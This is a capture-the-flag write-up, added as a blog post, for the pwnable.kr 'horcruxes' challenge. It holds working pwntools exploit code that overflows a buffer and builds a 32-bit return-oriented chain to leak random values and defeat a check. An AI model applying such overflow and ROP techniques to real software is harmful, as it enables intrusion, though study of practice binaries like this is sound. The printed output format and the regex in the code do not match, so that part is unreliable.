@@ -1,0 +1,82 @@
+---
+title: 'pwnable.kr - horcruxes'
+date: '2025-10-25'
+tags: ['pwn', 'binary exploitation', 'pwnable.kr', 'ROP', '32-bit']
+draft: false
+images: []
+summary: 'a 32 bit ROP challenge where the EXP values are randomized every run , so chain every A to G function so each one leaks its own value , then sum them up to beat the check'
+authors: ['default']
+---
+
+## Solution
+
+this is a cute little ROP challenge from pwnable.kr , and funny enough its the exact idea i later
+stole for my own [Aura](/blog/aura) challenge . the program seeds seven globals a to g from
+/dev/urandom and stores their sum in aura , the EXP you have to beat . each of the functions a to g
+just prints the value of one of those variables :
+
+```c
+void A() { printf("...\n"); printf("~Aura = +%u\n", a); }
+void B() { printf("...\n"); printf("~Aura = +%u\n", b); }
+// ... all the way to G
+```
+
+the catch is the values are random every single run , so i cant just read them once and hardcode the
+total . i have to leak them live , during the same run i submit the answer . the function with the
+overflow is ropme , and at the end it asks for the EXP we earned .
+
+### chaining A to G
+
+since its 32 bit , an ROP chain is just a list of return addresses stacked up . i overflow past the
+saved return address (offset 120 , found in gdb) , then stack the addresses of A through G so each one
+runs in turn and prints its variable , and finally return back into ropme so i can submit the sum
+
+```python
+from pwn import *
+import ctypes
+
+elf = ELF('./horcruxes')
+io = process('./horcruxes')
+
+A = elf.symbols['A']; B = elf.symbols['B']; C = elf.symbols['C']
+D = elf.symbols['D']; E = elf.symbols['E']; F = elf.symbols['F']
+G = elf.symbols['G']
+FUNC_START = elf.symbols['ropme']
+
+OFFSET = 120
+payload  = b'A' * OFFSET
+payload += p32(A) + p32(B) + p32(C) + p32(D)
+payload += p32(E) + p32(F) + p32(G)
+payload += p32(FUNC_START)
+
+io.sendlineafter(b'Menu:', b'0')
+io.sendlineafter(b'earned? : ', payload)
+```
+
+### scraping the leaks and fixing the math
+
+all seven functions dump their values , so i regex them out of the output and add them up . the one
+thing that got me the first time , the globals are unsigned 32 bit but the check treats the total as a
+signed int , so i mask to 32 bits and reinterpret as signed before sending it back
+
+```python
+output = io.recv().decode()
+io.sendline(b'0')
+
+import re
+numbers = list(map(int, re.findall(r'EXP \+(-?\d+)', output)))
+
+total_exp = sum(numbers) & 0xffffffff
+total_exp = ctypes.c_int32(total_exp).value       # back to signed
+print("Total Exp : ", total_exp)
+
+io.sendlineafter(b'earned? : ', str(total_exp).encode())
+print("The received flag is : ", io.recv().decode())
+```
+
+submit the right sum and the flag drops . leak everything in one chain , do the signed math right ,
+done .
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / pwnable.kr/horcruxes](https://github.com/HammadAhmedCheema/pwn/tree/main/pwnable.kr/horcruxes)
